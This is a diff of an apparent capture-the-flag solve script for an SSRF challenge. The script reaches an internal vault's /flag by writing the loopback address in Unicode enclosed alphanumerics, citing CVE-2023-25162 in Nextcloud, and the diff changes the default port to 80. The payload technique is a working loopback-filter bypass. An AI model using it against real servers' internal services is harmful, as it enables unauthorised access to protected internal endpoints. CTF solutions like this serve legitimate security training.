@@ -10,7 +10,7 @@ name the fetcher turns into 127.0.0.1, and the internal vault answers /flag.
 Upstream: HackerOne #1702864, CVE-2023-25162 (Nextcloud).
 
 Usage:
-  python3 solve.py                                  # local compose, vault on 8081
+  python3 solve.py                                  # local compose, vault on port 80
   python3 solve.py --app https://web-whispers-in-the-air.challs.alphabit.club:9092
 """
 
@@ -42,7 +42,7 @@ def preview(app, url, timeout=20.0):
 def main():
     parser = argparse.ArgumentParser()
     parser.add_argument("--app", default="http://127.0.0.1:8080")
-    parser.add_argument("--port", type=int, default=8081, help="vault port inside the app")
+    parser.add_argument("--port", type=int, default=80, help="vault port inside the app (8081 is the fallback listener)")
     args = parser.parse_args()
 
     try:
@@ -51,7 +51,9 @@ def main():
     except RuntimeError as error:
         print(f"[1] plain 127.0.0.1:{args.port} -> {error}")
 
-    payload = f"http://{LOOPBACK}:{args.port}/flag"
+    # Port 80 needs no explicit port in the URL, which is how the rumour words it.
+    authority = LOOPBACK if args.port == 80 else f"{LOOPBACK}:{args.port}"
+    payload = f"http://{authority}/flag"
     body = preview(args.app, payload).strip()
     # The payload is enclosed alphanumerics; print it ASCII-escaped so the script
     # works on consoles that are not UTF-8 (e.g. Windows cp1252).
